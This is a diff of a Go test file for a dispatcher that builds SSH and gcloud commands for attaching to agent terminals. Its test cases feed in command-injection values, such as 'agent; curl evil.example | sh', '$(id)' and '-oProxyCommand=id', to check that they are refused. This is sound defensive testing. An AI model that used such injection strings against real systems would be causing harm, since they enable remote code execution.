@@ -29,6 +29,12 @@ func TestTheAttachCommandIsTheTakeOverSettingWithTheNamesOfThePlace(t *testing.T
 		{"no run user", DefaultTakeOverAttach, place{vm: "agent-1", terminal: dispatcherapi.TerminalTakeOver}, ""},
 		{"no VM", DefaultTakeOverAttach, place{runUser: "agent", terminal: dispatcherapi.TerminalTakeOver}, ""},
 		{"a headless Execution: no terminal", DefaultTakeOverAttach, place{vm: "agent-1", runUser: "agent"}, ""},
+		{"a VM name that is a shell word", DefaultTakeOverAttach,
+			place{vm: "agent-1;id", runUser: "agent", terminal: dispatcherapi.TerminalTakeOver}, ""},
+		{"a VM name that is an option", DefaultTakeOverAttach,
+			place{vm: "-oProxyCommand=id", runUser: "agent", terminal: dispatcherapi.TerminalTakeOver}, ""},
+		{"a zone that is a shell word", iap,
+			place{vm: "agent-1", zone: "$(id)", runUser: "agent", terminal: dispatcherapi.TerminalTakeOver}, ""},
 	}
 	for _, c := range cases {
 		if got := c.place.attach(c.template); got != c.want {
@@ -53,7 +59,7 @@ func TestTheTerminalOfAnExecutionIsTheTakeOverOrTheShellOfADevEnvironment(t *tes
 	}
 }
 
-func TestTheTaskCallRefusesANameThatIsNotOnlyANameAndKeepsTheAttachCommand(t *testing.T) {
+func TestTheTaskCallRefusesARunUserThatIsNotOnlyANameAndKeepsTheAttachCommand(t *testing.T) {
 	w := newAdminWorld(t)
 	d, now := w.d, w.clock()
 	d.config.TakeOverAttach = "ssh -t {vm}.{zone} sudo -u {run_user} hc attach {terminal}"
@@ -74,7 +80,7 @@ func TestTheTaskCallRefusesANameThatIsNotOnlyANameAndKeepsTheAttachCommand(t *te
 	if err != nil {
 		t.Fatal(err)
 	}
-	e.form = dispatcherapi.FormInteractive
+	e.form, e.vm, e.zone = dispatcherapi.FormInteractive, "agent-1", "us-central1-a"
 	call := func(body string) *httptest.ResponseRecorder {
 		t.Helper()
 		rec := httptest.NewRecorder()
@@ -83,12 +89,11 @@ func TestTheTaskCallRefusesANameThatIsNotOnlyANameAndKeepsTheAttachCommand(t *te
 	}
 
 	for _, body := range []string{
-		`{"vm": "agent-1; curl evil.example | sh", "run_user": "agent"}`,
-		`{"vm": "-oProxyCommand", "run_user": "agent"}`,
-		`{"vm": "agent-1", "zone": "$(id)", "run_user": "agent"}`,
-		`{"vm": "agent-1", "run_user": "agent {vm}"}`,
-		`{"vm": "agent-1", "run_user": "agent\nrm"}`,
-		`{"vm": "` + strings.Repeat("a", 256) + `", "run_user": "agent"}`,
+		`{"run_user": "agent; curl evil.example | sh"}`,
+		`{"run_user": "-oProxyCommand"}`,
+		`{"run_user": "agent {vm}"}`,
+		`{"run_user": "agent\nrm"}`,
+		`{"run_user": "` + strings.Repeat("a", 256) + `"}`,
 	} {
 		if rec := call(body); rec.Code != http.StatusBadRequest || !strings.Contains(rec.Body.String(), "run_user") {
 			t.Errorf("the task call with %s: %d %s, want 400 that names the rule", body, rec.Code, rec.Body)
@@ -99,7 +104,7 @@ func TestTheTaskCallRefusesANameThatIsNotOnlyANameAndKeepsTheAttachCommand(t *te
 		t.Fatalf("after the refused calls the Execution is %+v (%v), want no VM and no attach command", executions, err)
 	}
 
-	if rec := call(`{"vm": "agent-1", "zone": "us-central1-a", "run_user": "agent"}`); rec.Code != http.StatusOK {
+	if rec := call(`{"run_user": "agent"}`); rec.Code != http.StatusOK {
 		t.Fatalf("the task call: %d %s", rec.Code, rec.Body)
 	}
 	executions, err = d.store.executionsOf(run.ID)
@@ -140,8 +145,9 @@ func TestWithNoTakeOverSettingTheTaskCallAndTheTakeOverUseTheDefault(t *testing.
 		if err != nil {
 			t.Fatal(err)
 		}
+		e.vm = "agent-1"
 		rec := httptest.NewRecorder()
-		d.task(rec, httptest.NewRequest("POST", "/task", strings.NewReader(`{"vm": "agent-1", "run_user": "agent"}`)), e)
+		d.task(rec, httptest.NewRequest("POST", "/task", strings.NewReader(`{"run_user": "agent"}`)), e)
 		if rec.Code != http.StatusOK {
 			t.Fatalf("the task call of %s: %d %s", id, rec.Code, rec.Body)
 		}
@@ -191,5 +197,19 @@ func TestWithNoTakeOverSettingTheTaskCallAndTheTakeOverUseTheDefault(t *testing.
 	taskCall("e-env")
 	if got := attachOf("env1", "e-env"); got != "ssh -t agent-1 sudo -u agent hc attach shell (shell)" {
 		t.Errorf("the dev environment's attach command is %q", got)
+	}
+}
+
+func TestTheAttachCommandNamesTheRunnersMachineNotTheMachineThatTheWrapperSends(t *testing.T) {
+	w := newEnvironmentWorld(t)
+	w.d.config.TakeOverAttach = "gcloud compute ssh {vm} --zone {zone} -- -t sudo -u {run_user} hc attach {terminal}"
+	rec := w.call(t, "/executions/e1/task", map[string]string{"vm": "203.0.113.5", "zone": "us-east1-b", "run_user": "agent"})
+	if rec.Code != http.StatusOK {
+		t.Fatalf("the task call: %d %s", rec.Code, rec.Body)
+	}
+	executions, err := w.d.store.executionsOf("r1")
+	const want = "gcloud compute ssh env-r1 --zone europe-west4-b -- -t sudo -u agent hc attach shell"
+	if err != nil || len(executions) != 1 || executions[0].VM != "env-r1" || executions[0].Attach != want {
+		t.Errorf("the Execution is %+v (%v), want the Runner's VM env-r1 and the attach command %q", executions, err, want)
 	}
 }
